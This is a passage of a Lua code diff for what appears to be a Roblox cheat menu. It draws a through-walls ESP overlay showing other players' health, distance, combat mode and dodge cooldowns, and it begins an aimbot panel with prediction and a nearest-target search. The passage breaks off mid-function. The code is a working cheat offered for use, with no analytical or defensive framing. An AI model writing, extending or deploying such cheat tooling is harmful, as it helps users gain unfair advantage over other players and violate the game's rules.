+    end
+    local function short(v)
+        v = math.floor(tonumber(v) or 0)
+        if v >= 1e6 then return math.floor(v/1e6).."M" end
+        if v >= 1e3 then return math.floor(v/1e3).."K" end
+        return tostring(v)
+    end
+    local function distText(v)
+        v = math.floor(tonumber(v) or 0)
+        if v >= 1000 then
+            local km = v/1000
+            return (km == math.floor(km) and math.floor(km) or string.format("%.1f",km)) .. "KM"
+        end
+        return v.."M"
+    end
+
+    local function isWhitelisted(p)
+        local hasAny = false
+        for _ in pairs(ESP.Whitelist) do
+            hasAny = true
+            break
+        end
+        
+        if not hasAny then return true end
+        return ESP.Whitelist[p.Name] == true
+    end
+
+    local function getModeValue(p)
+        local char = workspace:FindFirstChild(p.Name)
+        if char then
+            local combat = char:FindFirstChild("combat")
+            if combat then
+                local mode = combat:FindFirstChild("mode")
+                if mode then
+                    if mode:IsA("IntValue") then
+                        return mode.Value
+                    elseif mode:IsA("NumberValue") then
+                        return mode.Value
+                    elseif mode:IsA("StringValue") then
+                        return tonumber(mode.Value) or 0
+                    else
+                        local success, val = pcall(function() return mode.Value end)
+                        if success and val ~= nil then
+                            return tonumber(val) or 0
+                        end
+                    end
+                end
+            end
+        end
+        return 0
+    end
+
+    local function imageOf(inst)
+        if not inst then return "" end
+        if (inst:IsA("ImageButton") or inst:IsA("ImageLabel")) and inst.Image ~= "" then return inst.Image end
+        if (inst:IsA("Decal") or inst:IsA("Texture")) and inst.Texture ~= "" then return inst.Texture end
+        if inst:IsA("ValueBase") then local v = tostring(inst.Value); if v ~= "" then return v end end
+        return ""
+    end
+    local function deepImage(root, name)
+        if not root then return "" end
+        for _, d in ipairs(root:GetDescendants()) do
+            if string.lower(d.Name) == name then
+                local img = imageOf(d)
+                if img ~= "" then return img end
+                for _, c in ipairs(d:GetDescendants()) do
+                    local cn = string.lower(c.Name)
+                    if cn == "img" or cn == "icon" then local i = imageOf(c); if i ~= "" then return i end end
+                end
+                for _, c in ipairs(d:GetDescendants()) do local i = imageOf(c); if i ~= "" then return i end end
+            end
+        end
+        return ""
+    end
+    local function getJutsuIcon(name)
+        if iconCache[name] ~= nil then return iconCache[name] end
+        local img = ""
+        pcall(function()
+            local menu = RS.Main.ingame.Menu
+            local jt = menu and menu:FindFirstChild("JutsuTab")
+            if jt then img = deepImage(jt, name) end
+            if img == "" and menu then img = deepImage(menu, name) end
+        end)
+        if img == "" then pcall(function() img = deepImage(RS:FindFirstChild("alljutsu"), name) end) end
+        if img == "" then pcall(function() img = deepImage(RS, name) end) end
+        if img:match("^%d+$") then img = "rbxassetid://" .. img end
+        iconCache[name] = img
+        return img
+    end
+
+    local function scanDodges(p)
+        local res = {}
+        local keys = p:FindFirstChild("statz") and p.statz:FindFirstChild("keys")
+        if not keys then return res end
+        for _, slot in ipairs(keys:GetChildren()) do
+            if slot:IsA("ValueBase") then
+                local nm = string.lower(tostring(slot.Value))
+                if DODGE_NAMES[nm] then res[nm] = slot:FindFirstChild("cooldown") or false end
+            end
+        end
+        return res
+    end
+
+    local function createIconRow(holder, name, size)
+        local f = Instance.new("Frame")
+        f.Name = "J_"..name; f.Size = UDim2.new(0,size,0,size)
+        f.BackgroundTransparency = 1; f.Parent = holder
+        local icon = Instance.new("ImageLabel")
+        icon.Name = "Icon"; icon.Size = UDim2.fromScale(1,1); icon.BackgroundTransparency = 1
+        icon.Image = getJutsuIcon(name); icon.Parent = f
+        local cd = Instance.new("TextLabel")
+        cd.Name = "CD"; cd.Size = UDim2.fromScale(0.6,0.6); cd.Position = UDim2.fromScale(0.2,0.2)
+        cd.BackgroundTransparency = 1; cd.Font = Enum.Font.GothamBlack; cd.TextScaled = true
+        cd.TextColor3 = Color3.fromRGB(255,80,80); cd.TextStrokeColor3 = COLORS.Black
+        cd.TextStrokeTransparency = 0.3; cd.Text = ""; cd.ZIndex = 2; cd.Parent = f
+        return { frame=f, icon=icon, cd=cd }
+    end
+
+    local function makeText(parent, size, pos, textSize)
+        local t = Instance.new("TextLabel")
+        t.Size = size; t.Position = pos; t.BackgroundTransparency = 1
+        t.TextColor3 = COLORS.White; t.TextStrokeColor3 = COLORS.Black
+        t.TextStrokeTransparency = 0.58; t.Font = ESP.Font
+        t.TextSize = textSize or 14; t.TextXAlignment = Enum.TextXAlignment.Center
+        t.TextYAlignment = Enum.TextYAlignment.Center; t.TextTruncate = Enum.TextTruncate.AtEnd
+        t.Parent = parent
+        return t
+    end
+    local function outlineBox(parent, x, y, w, h, text, strokeColor)
+        local box = Instance.new("Frame")
+        box.Size = UDim2.new(0,w,0,h); box.Position = UDim2.new(0,x,0,y)
+        box.BackgroundTransparency = 1; box.Parent = parent
+        Instance.new("UICorner", box).CornerRadius = UDim.new(0,5)
+        local stroke = Instance.new("UIStroke")
+        stroke.Color = strokeColor or COLORS.White; stroke.Transparency = 0.28; stroke.Thickness = 1; stroke.Parent = box
+        local label = makeText(box, UDim2.fromScale(1,1), UDim2.fromScale(0,0), math.max(12, math.floor(h*0.90)))
+        label.Text = string.upper(text); label.TextStrokeTransparency = 0.62
+        return box, label, stroke
+    end
+
+    local function shouldShow(p, d)
+        if not ESP.Enabled or not ESP.Visible then return false end
+        if not d or not d.root or not d.root.Parent then return false end
+        if not isWhitelisted(p) then return false end
+        return true
+    end
+    local function clearPlayer(p)
+        local d = data[p]
+        if d and d.gui then pcall(function() d.gui:Destroy() end) end
+        data[p] = nil
+    end
+
+    local function getLayout()
+        local w = math.floor(BASE_WIDTH * ESP.Width)
+        local nameH = math.max(12, math.floor(BASE_NAME_H * ESP.Height))
+        local barH  = math.max(5,  math.floor(BASE_BAR_H  * ESP.Height))
+        local boxH  = math.max(13, math.floor(BASE_BOX_H  * ESP.Height))
+        local y = 0
+        local nameY = y
+        if ESP.ShowName then y += nameH + math.floor(5 * ESP.Height) end
+        local barY = y
+        if ESP.ShowHPBar then y += barH + math.floor(7 * ESP.Height) end
+        local statsY = y
+        local statCount = 0
+        if ESP.ShowMeter then statCount += 1 end
+        if ESP.ShowMD then statCount += 1 end
+        if ESP.ShowHPText then statCount += 1 end
+        if statCount > 0 then y += boxH + 4 end
+        return w, nameH, barH, boxH, nameY, barY, statsY, math.max(18,y), statCount
+    end
+
+    local function createPlayer(p, char)
+        if p == lp then return end
+        if not isWhitelisted(p) then return end
+        if data[p] and data[p].gui and data[p].gui.Parent then return end
+
+        local root = getRoot(char)
+        local hum  = getHumanoid(char)
+        local t0 = os.clock()
+        while char and char.Parent and (not root or not hum) and os.clock()-t0 < 6 do
+            task.wait(0.05); root = getRoot(char); hum = getHumanoid(char)
+        end
+        if not char or not char.Parent or not root or not hum then return end
+
+        local w, nameH, barH, boxH, nameY, barY, statsY, totalH, statCount = getLayout()
+
+        local gui = Instance.new("BillboardGui")
+        gui.Name = "karmazynESP"; gui.Size = UDim2.new(0,w,0,totalH)
+        gui.StudsOffset = Vector3.new(0,4.35,0); gui.AlwaysOnTop = true
+        gui.ResetOnSpawn = false; gui.MaxDistance = ESP.Range
+        gui.Adornee = root; gui.Enabled = shouldShow(p, {root=root}); gui.Parent = PlayerGui
+
+        local holder = Instance.new("Frame")
+        holder.Size = UDim2.fromScale(1,1); holder.BackgroundTransparency = 1; holder.Parent = gui
+        local scale = Instance.new("UIScale"); scale.Scale = ESP.Size; scale.Parent = holder
+
+        local nameLabel
+        if ESP.ShowName then
+            local nameBox = Instance.new("Frame")
+            nameBox.Size = UDim2.new(1,0,0,nameH); nameBox.Position = UDim2.new(0,0,0,nameY)
+            nameBox.BackgroundTransparency = 1; nameBox.Parent = holder
+            Instance.new("UICorner", nameBox).CornerRadius = UDim.new(0,5)
+            local ns = Instance.new("UIStroke"); ns.Color = COLORS.White; ns.Transparency = 0.35; ns.Thickness = 1; ns.Parent = nameBox
+            nameLabel = makeText(nameBox, UDim2.fromScale(1,1), UDim2.fromScale(0,0), math.max(14, math.floor(nameH*0.92)))
+            nameLabel.Text = string.upper(p.Name)
+        end
+
+        local hpBar
+        if ESP.ShowHPBar then
+            local barBg = Instance.new("Frame")
+            barBg.Size = UDim2.new(1,0,0,barH); barBg.Position = UDim2.new(0,0,0,barY)
+            barBg.BackgroundColor3 = COLORS.BarBg; barBg.BorderSizePixel = 0; barBg.ClipsDescendants = true; barBg.Parent = holder
+            Instance.new("UICorner", barBg).CornerRadius = UDim.new(1,0)
+            local bs = Instance.new("UIStroke"); bs.Color = COLORS.White; bs.Transparency = 0.45; bs.Thickness = 1; bs.Parent = barBg
+            hpBar = Instance.new("Frame")
+            hpBar.Size = UDim2.fromScale(1,1); hpBar.BackgroundColor3 = COLORS.Green; hpBar.BorderSizePixel = 0; hpBar.Parent = barBg
+            Instance.new("UICorner", hpBar).CornerRadius = UDim.new(1,0)
+        end
+
+        local distLabel, mdLabel, mdStroke, mdBox, hpLabel
+        if statCount > 0 then
+            local statW = math.floor((w - GAP*(statCount-1)) / statCount)
+            local x = 0
+            if ESP.ShowMeter then local _,label = outlineBox(holder, x, statsY, statW, boxH, "...M", COLORS.White); distLabel = label; x += statW + GAP end
+            if ESP.ShowMD then
+                local box,label,stroke = outlineBox(holder, x, statsY, statW, boxH, "MD ...", COLORS.White)
+                box.BackgroundColor3 = COLORS.Purple; box.BackgroundTransparency = 0.48
+                mdLabel = label; mdStroke = stroke; mdBox = box; x += statW + GAP
+            end
+            if ESP.ShowHPText then local _,label = outlineBox(holder, x, statsY, statW, boxH, "HP ...", COLORS.White); hpLabel = label end
+        end
+
+        local dodgeHolder, dodgeRows
+        if ESP.ShowDodge then
+            dodgeHolder = Instance.new("Frame")
+            dodgeHolder.Name = "DodgeHolder"; dodgeHolder.Size = UDim2.new(0, DODGE_ICON_SIZE, 1, 0)
+            dodgeHolder.Position = UDim2.new(0, w + 6, 0, 0); dodgeHolder.BackgroundTransparency = 1; dodgeHolder.Parent = holder
+            local ll = Instance.new("UIListLayout"); ll.Padding = UDim.new(0,3); ll.SortOrder = Enum.SortOrder.LayoutOrder
+            ll.HorizontalAlignment = Enum.HorizontalAlignment.Left; ll.VerticalAlignment = Enum.VerticalAlignment.Center; ll.Parent = dodgeHolder
+            dodgeRows = {}
+        end
+
+        data[p] = {
+            gui=gui, char=char, root=root, hum=hum,
+            hpBar=hpBar, hpLabel=hpLabel, distLabel=distLabel,
+            mdLabel=mdLabel, mdStroke=mdStroke, mdBox=mdBox, nameLabel=nameLabel,
+            dodgeHolder=dodgeHolder, dodgeRows=dodgeRows,
+            hp=-1, maxHp=-1, md=-1, dist=-1,
+        }
+    end
+
+    local function updateDodge(p, d)
+        if not d.dodgeHolder then return end
+        local active = scanDodges(p)
+        for nm, cdVal in pairs(active) do
+            local row = d.dodgeRows[nm]
+            if not row then row = createIconRow(d.dodgeHolder, nm, DODGE_ICON_SIZE); d.dodgeRows[nm] = row end
+            row.frame.Visible = true
+            local rem = (cdVal and tonumber(cdVal.Value)) or 0
+            if rem > 0 then row.cd.Text = tostring(rem); row.icon.ImageTransparency = 0.6
+            else row.cd.Text = ""; row.icon.ImageTransparency = 0 end
+        end
+        for nm, row in pairs(d.dodgeRows) do if not active[nm] then row.frame.Visible = false end end
+    end
+
+    local function rebuild()
+        for p in pairs(data) do clearPlayer(p) end
+        for _, p in ipairs(Players:GetPlayers()) do
+            if p ~= lp and p.Character and isWhitelisted(p) then task.spawn(createPlayer, p, p.Character) end
+        end
+    end
+
+    local function update()
+        if not ESP.Enabled or not ESP.Visible then return end
+        local myRoot = lp.Character and getRoot(lp.Character)
+        for p,d in pairs(data) do
+            if not p.Parent or not d.char or not d.char.Parent then clearPlayer(p); continue end
+            if not isWhitelisted(p) then
+                if d.gui then d.gui.Enabled = false end
+                continue
+            end
+            if not d.root or not d.root.Parent then d.root = getRoot(d.char); if d.gui then d.gui.Adornee = d.root end end
+            if not d.hum or not d.hum.Parent then d.hum = getHumanoid(d.char) end
+            if not d.gui or not d.root or not d.hum or d.hum.Health <= 0 then
+                if d.gui then d.gui.Enabled = false end; continue
+            end
+            local show = shouldShow(p, d)
+            if d.gui.Enabled ~= show then d.gui.Enabled = show end
+            if not show then continue end
+
+            local hp = math.floor(d.hum.Health)
+            local maxHp = math.max(1, math.floor(d.hum.MaxHealth))
+            local md = getModeValue(p)
+            local dist = myRoot and math.floor((d.root.Position - myRoot.Position).Magnitude) or 0
+            local bucket = math.floor(dist/25)*25
+            local frac = math.clamp(hp/maxHp, 0, 1)
+
+            if d.hp ~= hp or d.maxHp ~= maxHp then
+                d.hp = hp; d.maxHp = maxHp
+                if d.hpBar then d.hpBar.Size = UDim2.new(frac,0,1,0); d.hpBar.BackgroundColor3 = hpColor(frac) end
+                if d.hpLabel then d.hpLabel.Text = string.upper("HP "..short(hp)) end
+            end
+            if d.md ~= md then
+                d.md = md
+                if d.mdLabel then d.mdLabel.Text = string.upper("MD "..tostring(md)) end
+                local c = mdPurple(md)
+                if d.mdBox then d.mdBox.BackgroundColor3 = c; d.mdBox.BackgroundTransparency = 0.45 end
+            end
+            if d.dist ~= bucket then
+                d.dist = bucket
+                if d.distLabel then d.distLabel.Text = string.upper(distText(bucket)) end
+            end
+            if d.dodgeHolder then updateDodge(p, d) end
+        end
+    end
+
+    local function watch(p)
+        if p == lp then return end
+        if conns[p] then for _,c in ipairs(conns[p]) do pcall(function() c:Disconnect() end) end end
+        conns[p] = {}
+        table.insert(conns[p], trackConnection(p.CharacterAdded:Connect(function(char) 
+            if ESP.Enabled and ESP.Visible and isWhitelisted(p) then
+                task.defer(function() createPlayer(p, char) end) 
+            end
+        end)))
+        table.insert(conns[p], trackConnection(p.CharacterRemoving:Connect(function() clearPlayer(p) end)))
+        if p.Character and ESP.Enabled and ESP.Visible and isWhitelisted(p) then
+            task.defer(function() createPlayer(p, p.Character) end) 
+        end
+    end
+
+    for _,p in ipairs(Players:GetPlayers()) do watch(p) end
+    trackConnection(Players.PlayerAdded:Connect(watch))
+    trackConnection(Players.PlayerRemoving:Connect(function(p) clearPlayer(p) end))
+    trackConnection(RunService.Heartbeat:Connect(function(dt)
+        if not ESP.Enabled or not ESP.Visible then return end
+        acc += dt
+        if acc >= ESP.UpdateRate then acc = 0; update() end
+    end))
+
+    local win = Instance.new("Frame", page2)
+    win.Size = UDim2.new(0, 320, 0, 300)
+    win.Position = UDim2.new(0, 15, 0, 12)
+    win.BackgroundColor3 = Color3.fromRGB(13, 14, 20)
+    win.BorderSizePixel = 0
+    Instance.new("UICorner", win).CornerRadius = UDim.new(0, 10)
+    local winStroke = Instance.new("UIStroke", win)
+    winStroke.Color = Color3.fromRGB(48, 50, 66)
+    winStroke.Thickness = 1.2
+
+    local header = Instance.new("Frame", win)
+    header.Size = UDim2.new(1, 0, 0, 32)
+    header.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    header.BorderSizePixel = 0
+    Instance.new("UICorner", header).CornerRadius = UDim.new(0, 10)
+    local headerFix = Instance.new("Frame", header)
+    headerFix.Size = UDim2.new(1, 0, 0, 10)
+    headerFix.Position = UDim2.new(0, 0, 1, -10)
+    headerFix.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    headerFix.BorderSizePixel = 0
+
+    local title = Instance.new("TextLabel", header)
+    title.Size = UDim2.new(1, -16, 1, 0)
+    title.Position = UDim2.new(0, 12, 0, 0)
+    title.Text = "ESP"
+    title.Font = Enum.Font.GothamBold
+    title.TextSize = 14
+    title.TextColor3 = Color3.fromRGB(240, 240, 250)
+    title.BackgroundTransparency = 1
+    title.TextXAlignment = Enum.TextXAlignment.Left
+
+    local content = Instance.new("Frame", win)
+    content.Size = UDim2.new(1, -20, 1, -44)
+    content.Position = UDim2.new(0, 10, 0, 38)
+    content.BackgroundTransparency = 1
+
+    local y = 0
+
+    local masterBtn = Instance.new("TextButton", content)
+    masterBtn.Size = UDim2.new(0, 130, 0, 28)
+    masterBtn.Position = UDim2.new(0, 0, 0, y)
+    masterBtn.Text = "ESP: OFF"
+    masterBtn.Font = Enum.Font.GothamBold
+    masterBtn.TextSize = 13
+    masterBtn.BackgroundColor3 = Color3.fromRGB(180, 40, 40)
+    masterBtn.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", masterBtn).CornerRadius = UDim.new(0, 6)
+
+    local bindBtn = Instance.new("TextButton", content)
+    bindBtn.Size = UDim2.new(0, 130, 0, 28)
+    bindBtn.Position = UDim2.new(0, 140, 0, y)
+    bindBtn.Text = "BIND: 1"
+    bindBtn.Font = Enum.Font.GothamSemibold
+    bindBtn.TextSize = 12
+    bindBtn.BackgroundColor3 = Color3.fromRGB(25, 26, 36)
+    bindBtn.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", bindBtn).CornerRadius = UDim.new(0, 6)
+    y += 36
+
+    local function addToggle(text, key, default, col)
+        local btn = Instance.new("TextButton", content)
+        btn.Size = UDim2.new(0, 145, 0, 26)
+        btn.Position = UDim2.new(0, col == 1 and 0 or 155, 0, y)
+        btn.Text = text .. ": " .. (default and "ON" or "OFF")
+        btn.Font = Enum.Font.Gotham
+        btn.TextSize = 12
+        btn.BackgroundColor3 = default and Color3.fromRGB(0, 140, 60) or Color3.fromRGB(48, 50, 66)
+        btn.TextColor3 = Color3.new(1,1,1)
+        Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 5)
+
+        trackConnection(btn.MouseButton1Click:Connect(function()
+            ESP[key] = not ESP[key]
+            btn.Text = text .. ": " .. (ESP[key] and "ON" or "OFF")
+            btn.BackgroundColor3 = ESP[key] and Color3.fromRGB(0, 140, 60) or Color3.fromRGB(48, 50, 66)
+            rebuild()
+        end))
+        return btn
+    end
+
+    addToggle("Name", "ShowName", true, 1)
+    addToggle("HP Bar", "ShowHPBar", true, 2)
+    y += 30
+    addToggle("Distance", "ShowMeter", true, 1)
+    addToggle("MD", "ShowMD", true, 2)
+    y += 30
+    addToggle("HP Text", "ShowHPText", true, 1)
+    addToggle("Dodge", "ShowDodge", true, 2)
+    y += 30
+
+    local function addNum(label, key, def, minV, maxV, xPos)
+        local lbl = Instance.new("TextLabel", content)
+        lbl.Size = UDim2.new(0, 50, 0, 22)
+        lbl.Position = UDim2.new(0, xPos, 0, y)
+        lbl.Text = label
+        lbl.Font = Enum.Font.Gotham
+        lbl.TextSize = 12
+        lbl.TextColor3 = Color3.fromRGB(180, 180, 190)
+        lbl.BackgroundTransparency = 1
+        lbl.TextXAlignment = Enum.TextXAlignment.Left
+
+        local box = Instance.new("TextBox", content)
+        box.Size = UDim2.new(0, 50, 0, 22)
+        box.Position = UDim2.new(0, xPos + 48, 0, y)
+        box.Text = tostring(def)
+        box.Font = Enum.Font.Code
+        box.TextSize = 12
+        box.BackgroundColor3 = Color3.fromRGB(40, 40, 46)
+        box.TextColor3 = Color3.new(1,1,1)
+        Instance.new("UICorner", box).CornerRadius = UDim.new(0, 5)
+
+        trackConnection(box.FocusLost:Connect(function()
+            local v = tonumber(box.Text)
+            if v then
+                ESP[key] = math.clamp(v, minV, maxV)
+                box.Text = tostring(ESP[key])
+                rebuild()
+            else
+                box.Text = tostring(ESP[key])
+            end
+        end))
+    end
+
+    addNum("Size", "Size", 0.70, 0.2, 3, 0)
+    addNum("W", "Width", 1.60, 0.4, 4, 110)
+    addNum("H", "Height", 1.10, 0.3, 3, 210)
+    y += 26
+
+    local pickerLabel = Instance.new("TextLabel", content)
+    pickerLabel.Size = UDim2.new(1, 0, 0, 18)
+    pickerLabel.Position = UDim2.new(0, 0, 0, y)
+    pickerLabel.Text = "Click players to select (empty = all):"
+    pickerLabel.Font = Enum.Font.Gotham
+    pickerLabel.TextSize = 11
+    pickerLabel.TextColor3 = Color3.fromRGB(180, 180, 190)
+    pickerLabel.BackgroundTransparency = 1
+    pickerLabel.TextXAlignment = Enum.TextXAlignment.Left
+    y += 20
+
+    local playerList = Instance.new("ScrollingFrame", content)
+    playerList.Size = UDim2.new(1, 0, 0, 80)
+    playerList.Position = UDim2.new(0, 0, 0, y)
+    playerList.BackgroundColor3 = Color3.fromRGB(35, 35, 40)
+    playerList.BorderSizePixel = 0
+    playerList.ScrollBarThickness = 3
+    playerList.ScrollBarImageColor3 = Color3.fromRGB(72, 74, 94)
+    playerList.CanvasSize = UDim2.new(0, 0, 0, 0)
+    playerList.AutomaticCanvasSize = Enum.AutomaticSize.Y
+    Instance.new("UICorner", playerList).CornerRadius = UDim.new(0, 5)
+
+    local playerListLayout = Instance.new("UIListLayout", playerList)
+    playerListLayout.Padding = UDim.new(0, 3)
+    playerListLayout.SortOrder = Enum.SortOrder.LayoutOrder
+
+    local function refreshPlayerList()
+        for _, child in ipairs(playerList:GetChildren()) do
+            if child:IsA("TextButton") then child:Destroy() end
+        end
+        
+        for _, p in ipairs(Players:GetPlayers()) do
+            if p ~= lp then
+                local btn = Instance.new("TextButton", playerList)
+                btn.Size = UDim2.new(1, -6, 0, 22)
+                btn.Position = UDim2.new(0, 3, 0, 0)
+                btn.Text = p.Name .. (ESP.Whitelist[p.Name] and " ✓" or "")
+                btn.Font = Enum.Font.Gotham
+                btn.TextSize = 11
+                btn.BackgroundColor3 = ESP.Whitelist[p.Name] and Color3.fromRGB(0, 140, 60) or Color3.fromRGB(25, 26, 36)
+                btn.TextColor3 = Color3.new(1,1,1)
+                btn.AutoButtonColor = false
+                Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 4)
+
+                trackConnection(btn.MouseButton1Click:Connect(function()
+                    if ESP.Whitelist[p.Name] then
+                        ESP.Whitelist[p.Name] = nil
+                    else
+                        ESP.Whitelist[p.Name] = true
+                    end
+                    refreshPlayerList()
+                    rebuild()
+                end))
+            end
+        end
+    end
+
+    refreshPlayerList()
+    trackConnection(Players.PlayerAdded:Connect(function() task.wait(0.5); refreshPlayerList() end))
+    trackConnection(Players.PlayerRemoving:Connect(function() task.wait(0.5); refreshPlayerList() end))
+
+    local listening = false
+    trackConnection(bindBtn.MouseButton1Click:Connect(function()
+        listening = true
+        bindBtn.Text = "PRESS..."
+    end))
+
+    trackConnection(UserInputService.InputBegan:Connect(function(input, gp)
+        if listening and input.UserInputType == Enum.UserInputType.Keyboard then
+            ESP.Keybind = input.KeyCode
+            bindBtn.Text = "BIND: " .. input.KeyCode.Name
+            listening = false
+        elseif not gp and input.KeyCode == ESP.Keybind and isUnlocked then
+            ESP.Visible = not ESP.Visible
+            if ESP.Visible and not ESP.Enabled then
+                ESP.Enabled = true
+                rebuild()
+            end
+            masterBtn.Text = ESP.Visible and "ESP: ON" or "ESP: OFF"
+            masterBtn.BackgroundColor3 = ESP.Visible and Color3.fromRGB(0, 150, 60) or Color3.fromRGB(180, 40, 40)
+            for p,d in pairs(data) do
+                if d.gui then d.gui.Enabled = shouldShow(p, d) end
+            end
+        end
+    end))
+
+    trackConnection(masterBtn.MouseButton1Click:Connect(function()
+        ESP.Visible = not ESP.Visible
+        if ESP.Visible and not ESP.Enabled then
+            ESP.Enabled = true
+            rebuild()
+        end
+        masterBtn.Text = ESP.Visible and "ESP: ON" or "ESP: OFF"
+        masterBtn.BackgroundColor3 = ESP.Visible and Color3.fromRGB(0, 150, 60) or Color3.fromRGB(180, 40, 40)
+        for p,d in pairs(data) do
+            if d.gui then d.gui.Enabled = shouldShow(p, d) end
+        end
+    end))
+
+    if registerCleanup then
+        registerCleanup(function()
+            for p, connList in pairs(conns) do
+                if type(connList) == "table" then
+                    for _, c in ipairs(connList) do
+                        pcall(function() c:Disconnect() end)
+                    end
+                elseif type(connList) == "userdata" then
+                    pcall(function() connList:Disconnect() end)
+                end
+            end
+            conns = {}
+            
+            for p, d in pairs(data) do
+                if d and d.gui then
+                    pcall(function() d.gui:Destroy() end)
+                end
+            end
+            data = {}
+            
+            ESP.Enabled = false
+            ESP.Visible = false
+            _G.karmazynESP = nil
+        end)
+    end
+    
+    _G.karmazynESP = ESP
+end
+
+do
+    local aimEnabled = false
+    local aimPrediction = 0.187
+    local fovRadius = 500
+    local aimBind = Enum.UserInputType.MouseButton3
+    local aimBindMode = "Toggle"
+    local bindingAim = false
+    local currentTarget = nil
+
+    local win = Instance.new("Frame", page2)
+    win.Size = UDim2.new(0, 400, 0, 180)
+    win.Position = UDim2.new(0, 345, 0, 12)
+    win.BackgroundColor3 = Color3.fromRGB(13, 14, 20)
+    win.BorderSizePixel = 0
+    Instance.new("UICorner", win).CornerRadius = UDim.new(0, 10)
+    local winStroke = Instance.new("UIStroke", win)
+    winStroke.Color = Color3.fromRGB(48, 50, 66)
+    winStroke.Thickness = 1.2
+
+    local header = Instance.new("Frame", win)
+    header.Size = UDim2.new(1, 0, 0, 32)
+    header.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    header.BorderSizePixel = 0
+    Instance.new("UICorner", header).CornerRadius = UDim.new(0, 10)
+    local headerFix = Instance.new("Frame", header)
+    headerFix.Size = UDim2.new(1, 0, 0, 10)
+    headerFix.Position = UDim2.new(0, 0, 1, -10)
+    headerFix.BackgroundColor3 = Color3.fromRGB(20, 21, 29)
+    headerFix.BorderSizePixel = 0
+
+    local title = Instance.new("TextLabel", header)
+    title.Size = UDim2.new(1, -16, 1, 0)
+    title.Position = UDim2.new(0, 12, 0, 0)
+    title.Text = "AIMBOT"
+    title.Font = Enum.Font.GothamBold
+    title.TextSize = 14
+    title.TextColor3 = Color3.fromRGB(240, 240, 250)
+    title.BackgroundTransparency = 1
+    title.TextXAlignment = Enum.TextXAlignment.Left
+
+    local content = Instance.new("Frame", win)
+    content.Size = UDim2.new(1, -20, 1, -44)
+    content.Position = UDim2.new(0, 10, 0, 38)
+    content.BackgroundTransparency = 1
+
+    local y = 0
+
+    local aimBindBtn = Instance.new("TextButton", content)
+    aimBindBtn.Size = UDim2.new(0, 170, 0, 28)
+    aimBindBtn.Position = UDim2.new(0, 0, 0, y)
+    aimBindBtn.Text = "BIND: MB3"
+    aimBindBtn.Font = Enum.Font.GothamSemibold
+    aimBindBtn.TextSize = 12
+    aimBindBtn.BackgroundColor3 = Color3.fromRGB(25, 26, 36)
+    aimBindBtn.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", aimBindBtn).CornerRadius = UDim.new(0, 6)
+
+    local aimModeBtn = Instance.new("TextButton", content)
+    aimModeBtn.Size = UDim2.new(0, 170, 0, 28)
+    aimModeBtn.Position = UDim2.new(0, 180, 0, y)
+    aimModeBtn.Text = "Mode: Toggle"
+    aimModeBtn.Font = Enum.Font.GothamSemibold
+    aimModeBtn.TextSize = 12
+    aimModeBtn.BackgroundColor3 = Color3.fromRGB(25, 26, 36)
+    aimModeBtn.TextColor3 = Color3.new(1,1,1)
+    Instance.new("UICorner", aimModeBtn).CornerRadius = UDim.new(0, 6)
+    y += 36
+
+    local predLabel = Instance.new("TextLabel", content)
+    predLabel.Size = UDim2.new(0, 170, 0, 22)
+    predLabel.Position = UDim2.new(0, 0, 0, y)
+    predLabel.Text = "Prediction:"
+    predLabel.Font = Enum.Font.Gotham
+    predLabel.TextSize = 12
+    predLabel.TextColor3 = Color3.fromRGB(180, 180, 190)
+    predLabel.BackgroundTransparency = 1
+    predLabel.TextXAlignment = Enum.TextXAlignment.Left
+
+    local predBox = Instance.new("TextBox", content)
+    predBox.Size = UDim2.new(0, 170, 0, 28)
+    predBox.Position = UDim2.new(0, 180, 0, y)
+    predBox.BackgroundColor3 = Color3.fromRGB(40, 40, 46)
+    predBox.TextColor3 = Color3.new(1, 1, 1)
+    predBox.Font = Enum.Font.Code
+    predBox.TextSize = 12
+    predBox.PlaceholderText = "0.187"
+    predBox.Text = "0.187"
+    Instance.new("UICorner", predBox).CornerRadius = UDim.new(0, 5)
+    y += 32
+
+    local fovLabel = Instance.new("TextLabel", content)
+    fovLabel.Size = UDim2.new(0, 170, 0, 22)
+    fovLabel.Position = UDim2.new(0, 0, 0, y)
+    fovLabel.Text = "FOV Radius:"
+    fovLabel.Font = Enum.Font.Gotham
+    fovLabel.TextSize = 12
+    fovLabel.TextColor3 = Color3.fromRGB(180, 180, 190)
+    fovLabel.BackgroundTransparency = 1
+    fovLabel.TextXAlignment = Enum.TextXAlignment.Left
+
+    local fovBox = Instance.new("TextBox", content)
+    fovBox.Size = UDim2.new(0, 170, 0, 28)
+    fovBox.Position = UDim2.new(0, 180, 0, y)
+    fovBox.BackgroundColor3 = Color3.fromRGB(40, 40, 46)
+    fovBox.TextColor3 = Color3.new(1, 1, 1)
+    fovBox.Font = Enum.Font.Code
+    fovBox.TextSize = 12
+    fovBox.PlaceholderText = "500"
+    fovBox.Text = "500"
+    Instance.new("UICorner", fovBox).CornerRadius = UDim.new(0, 5)
+    y += 36
+
+    local statusLabel = Instance.new("TextLabel", content)
+    statusLabel.Size = UDim2.new(1, 0, 0, 30)
+    statusLabel.Position = UDim2.new(0, 0, 0, y)
+    statusLabel.Text = "● OFF"
+    statusLabel.Font = Enum.Font.GothamBold
+    statusLabel.TextSize = 14
+    statusLabel.TextColor3 = Color3.fromRGB(239, 68, 68)
+    statusLabel.BackgroundTransparency = 1
+    statusLabel.TextXAlignment = Enum.TextXAlignment.Center
+
+    local function FindNearestEnemy()
+        local ClosestDistance = fovRadius
+        local ClosestPlayer = nil
+        local CenterPosition = Vector2.new(
+            game:GetService("GuiService"):GetScreenResolution().X / 2,
+            game:GetService("GuiService"):GetScreenResolution().Y / 2
+        )
+
+        for _, Player in ipairs(Players:GetPlayers()) do
+            if Player ~= lp then
+                local Character = Player.Character
+                if Character and Character:FindFirstChild("HumanoidRootPart") and Character:FindFirstChild("Humanoid") and Character.Humanoid.Health > 0 then
+                    local Position, IsVisibleOnViewport = workspace.CurrentCamera:WorldToViewportPoint(Character.HumanoidRootPart.Position)
+
+                    if IsVisibleOnViewport then
+                        local Distance = (CenterPosition - Vector2.new(Position.X, Position.Y)).Magnitude
+                        if Distance < ClosestDistance then
